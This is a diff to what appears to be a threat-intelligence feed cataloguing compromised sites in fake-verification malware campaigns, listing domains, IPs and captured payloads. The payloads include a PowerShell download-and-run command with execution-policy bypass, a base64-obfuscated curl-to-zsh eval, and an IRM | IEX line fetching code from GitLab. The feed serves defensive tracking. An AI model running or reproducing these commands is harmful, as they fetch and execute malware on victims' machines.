@@ -1,5 +1,46 @@
 [
   {
+    "UrlDomain": "lauramarrone.ar",
+    "DeliveryUrl": [
+      "sentrydb.org",
+      "waluex.com"
+    ],
+    "PayloadUrl": [
+      "https://waluex.com/HOb3znr",
+      "https://platform.twitter.com/jot.html"
+    ],
+    "IP": [
+      "144.217.61.179"
+    ],
+    "Related": [],
+    "Payload": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/HOb3znr';powershell -ep bypass -File $fl\"",
+    "ResolvedDownloadUrl": [
+      "https://waluex.com/HOb3znr"
+    ],
+    "ReportId": "cmxgdazz702690omlcxiyqmaq",
+    "ScannedAt": "2026-12-09T16:53:54.036000+00:00"
+  },
+  {
+    "UrlDomain": "www.wbenjamin.de",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "178.77.109.64"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29947250",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_aa46=4ae930af;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC85ZDllZjM5NzExY2E4Mjk1MmJjMmQ4ZGY1YTk1MTU4Y2FjZTY1ZTNhY2Q5NzNiMzFmZTgwNjM1ODBkOTE2ZGIzJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxgdacnd025r0omluajq720n",
+    "ScannedAt": "2026-12-09T16:53:23.801000+00:00"
+  },
+  {
     "UrlDomain": "onlinendts.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -8891,27 +8932,5 @@
     ],
     "ReportId": "cmx528h9p01sz0omlbgs16gna",
     "ScannedAt": "2026-12-01T18:58:32.749000+00:00"
-  },
-  {
-    "UrlDomain": "cultour-mne-kos.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
-    ],
-    "IP": [
-      "162.251.85.174"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
-    ],
-    "ReportId": "cmx4xwtx101rt0omlt2kxoc9j",
-    "ScannedAt": "2026-12-01T16:57:30.819000+00:00"
   }
 ]
